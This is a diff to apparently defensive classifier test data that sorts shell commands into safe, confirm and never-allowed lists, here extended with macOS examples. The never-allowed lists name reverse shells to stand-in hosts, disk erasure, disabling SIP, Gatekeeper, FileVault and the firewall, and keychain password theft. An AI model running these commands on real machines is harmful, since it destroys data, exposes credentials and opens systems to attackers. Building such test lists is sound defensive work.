@@ -21,6 +21,12 @@ LOOKS = [
     "cat notes.txt | grep milk",
     "whoami; hostname",
     "Get-Process | Select-Object -First 5",
+    "sw_vers",
+    "brew list --versions",
+    "defaults read com.apple.dock orientation",
+    "diskutil list",
+    "pmset -g batt",
+    "networksetup -getairportnetwork en0",
 ]
 CHANGES = [
     "npm create vite@latest shop -- --template react",
@@ -39,6 +45,13 @@ CHANGES = [
     "ls $(cat list.txt)",
     "find . -name '*.py' -exec touch {} +",
     "robocopy C:\\Users\\w\\Documents D:\\backup /E",
+    # Of a Mac.
+    "open -a Safari https://example.org",
+    "osascript -e 'display notification \"Done\"'",
+    "screencapture -x screen.png",
+    "brew install jq",
+    # A project may have a folder that is called like the one of the system.
+    "touch src/library/cookies.ts",
 ]
 ASKED = [
     ("rm -rf node_modules", "deletes"),
@@ -76,6 +89,20 @@ ASKED = [
     ("npm publish", "sends something out"),
     ("cat .env", "password or a key"),
     ("echo $GITHUB_TOKEN", "password or a key"),
+    # Of a Mac.
+    ("osascript -e 'tell application \"Finder\" to empty the trash'", "deletes"),
+    ("osascript -e 'tell application \"System Events\" to shut down'", "switches the computer off"),
+    ("pmset sleepnow", "switches the computer off"),
+    ('osascript -e \'tell application "System Events" to keystroke "v" using command down\'', "presses keys"),
+    ('osascript -e \'tell application "Messages" to send "hi" to buddy 1\'', "sends something out"),
+    ("defaults write com.apple.dock autohide -bool true", "changes how the computer"),
+    ("launchctl bootout gui/501/com.example.helper", "changes how the computer"),
+    ("networksetup -setairportpower en0 off", "changes how the computer"),
+    ("osascript -e 'do shell script \"ls\" with administrator privileges'", "changes how the computer"),
+    ("xattr -d com.apple.quarantine Some.app", "changes how the computer"),
+    ("dscl . -create /Users/guest", "changes how the computer"),
+    ("tccutil reset All", "changes how the computer"),
+    ("python3 -c 'import objc'", "reaches into the system"),
 ]
 NEVER = [
     ("exec(__import__('base64').b64decode('cHJpbnQoMSk='))", "hidden"),
@@ -110,6 +137,19 @@ NEVER = [
     ("openssl rsa -in server.pem", "keys, saved passwords"),
     ("nc -e /bin/sh example.org 4444", "opens this computer"),
     ("bash -i >& /dev/tcp/203.0.113.9/4444 0>&1", "opens this computer"),
+    # Of a Mac.
+    ("diskutil eraseDisk APFS Empty /dev/disk4", "rewrites a disk"),
+    ("diskutil apfs deleteContainer disk3", "rewrites a disk"),
+    ("nvram boot-args=-v", "rewrites a disk"),
+    ("sudo spctl --global-disable", "switches off a protection"),
+    ("csrutil authenticated-root disable", "switches off a protection"),
+    ("fdesetup disable", "switches off a protection"),
+    ("/usr/libexec/ApplicationFirewall/socketfilterfw --setglobalstate off", "switches off a protection"),
+    ("tmutil deletelocalsnapshots /", "switches off a protection"),
+    ("sqlite3 /Library/Application\\ Support/com.apple.TCC/TCC.db .dump", "switches off a protection"),
+    ("security find-generic-password -wa github", "keys, saved passwords"),
+    ("cp ~/Library/Keychains/login.keychain-db .", "keys, saved passwords"),
+    ("ls /Users/sara/Library/Application\\ Support/Google/Chrome/Default", "keys, saved passwords"),
 ]
 
 
